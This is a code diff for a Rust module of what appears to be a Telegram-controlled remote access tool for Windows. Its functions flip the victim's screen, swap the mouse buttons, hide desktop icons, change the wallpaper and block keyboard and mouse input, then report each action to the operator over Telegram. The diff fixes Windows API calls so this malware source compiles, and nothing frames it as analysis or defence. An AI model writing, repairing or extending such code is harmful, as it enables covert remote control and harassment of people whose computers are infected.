@@ -2,7 +2,6 @@ use std::process::Command;
 use reqwest::blocking::Client;
 use crate::telegram::send_message;
 use windows::Win32::UI::WindowsAndMessaging::*;
-use windows::Win32::System::WindowsProgramming::SystemParametersInfoW;
 use windows::Win32::UI::Input::KeyboardAndMouse::BlockInput;
 use windows::core::PCSTR;
 
@@ -21,20 +20,28 @@ pub fn screen_flip(client: &Client) {
     send_message(client, "<b>Screen</b>\n<pre>flipped 180 degrees</pre>");
 }
 
-// #3: swap mouse buttons
+// #3: swap mouse buttons — SystemParametersInfoW with newtype wraps
 pub fn swap_mouse(client: &Client) {
     unsafe {
-        let _ = SystemParametersInfoW(0x0021, 1, None, 0);  // SPI_SETSWAPBUTTONS, TRUE
+        let _ = SystemParametersInfoW(
+            SYSTEM_PARAMETERS_INFO_ACTION(0x0021),
+            1,
+            None,
+            SYSTEM_PARAMETERS_INFO_UPDATE_FLAGS(0),
+        );
     }
     send_message(client, "<b>Mouse</b>\n<pre>buttons swapped</pre>");
 }
 
-// #6: hide desktop icons
+// #6: hide desktop icons — FindWindowA returns HWND directly (not Result)
 pub fn hide_desktop(client: &Client) {
     unsafe {
-        if let Ok(progman) = FindWindowA(PCSTR(b"Progman\0".as_ptr()), PCSTR::null()) {
-            if let Ok(defview) = FindWindowExA(progman, None, PCSTR(b"SHELLDLL_DefView\0".as_ptr()), PCSTR::null()) {
-                if let Ok(list) = FindWindowExA(defview, None, PCSTR(b"SysListView32\0".as_ptr()), PCSTR::null()) {
+        let progman = FindWindowA(PCSTR(b"Progman\0".as_ptr()), PCSTR::null());
+        if !progman.is_invalid() {
+            let defview = FindWindowExA(progman, None, PCSTR(b"SHELLDLL_DefView\0".as_ptr()), PCSTR::null());
+            if !defview.is_invalid() {
+                let list = FindWindowExA(defview, None, PCSTR(b"SysListView32\0".as_ptr()), PCSTR::null());
+                if !list.is_invalid() {
                     let _ = ShowWindow(list, SW_HIDE);
                 }
             }
@@ -43,19 +50,24 @@ pub fn hide_desktop(client: &Client) {
     send_message(client, "<b>Desktop</b>\n<pre>icons hidden</pre>");
 }
 
-// #7: change wallpaper
+// #7: change wallpaper — pvparam expects *mut not *const
 pub fn set_wallpaper(client: &Client, path: &str) {
     if path.is_empty() {
         return send_message(client, "<b>Error</b>\n<pre>Usage: #wallpaper &lt;path&gt;</pre>");
     }
     let path_w: Vec<u16> = path.encode_utf16().chain(std::iter::once(0)).collect();
     unsafe {
-        let _ = SystemParametersInfoW(0x0014, 0, Some(path_w.as_ptr() as *const _), 0x01 | 0x02);
+        let _ = SystemParametersInfoW(
+            SYSTEM_PARAMETERS_INFO_ACTION(0x0014),
+            0,
+            Some(path_w.as_ptr() as *mut _),
+            SYSTEM_PARAMETERS_INFO_UPDATE_FLAGS(0x01 | 0x02),
+        );
     }
     send_message(client, &format!("<b>Wallpaper</b>\n<pre>set to {}</pre>", path));
 }
 
-// #8: block input for N seconds (max 300)
+// #8: block input for N seconds
 pub fn block_input(client: &Client, args: &str) {
     let secs: u64 = args.parse().unwrap_or(10);
     if secs > 300 {
